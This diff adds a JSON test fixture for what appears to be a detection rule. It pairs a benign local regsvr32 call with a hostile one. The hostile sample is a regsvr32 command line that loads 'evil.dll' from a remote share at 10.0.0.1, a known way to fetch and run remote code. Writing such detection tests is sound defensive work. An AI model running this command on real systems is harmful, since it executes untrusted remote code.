@@ -1,0 +1,11 @@
+{
+  "matching": {
+    "image": "C:\\Windows\\System32\\regsvr32.exe",
+    "cmdline": "regsvr32.exe /s /n /u /i:\\\\10.0.0.1\\share\\evil.dll scrobj.dll"
+  },
+  "non_matching": {
+    "image": "C:\\Windows\\System32\\regsvr32.exe",
+    "cmdline": "regsvr32.exe /s C:\\Windows\\System32\\scrobj.dll",
+    "note": "Near miss: registering a local DLL uses single backslashes; the boundary is the '\\\\' UNC prefix of a remote share, not regsvr32 itself."
+  }
+}
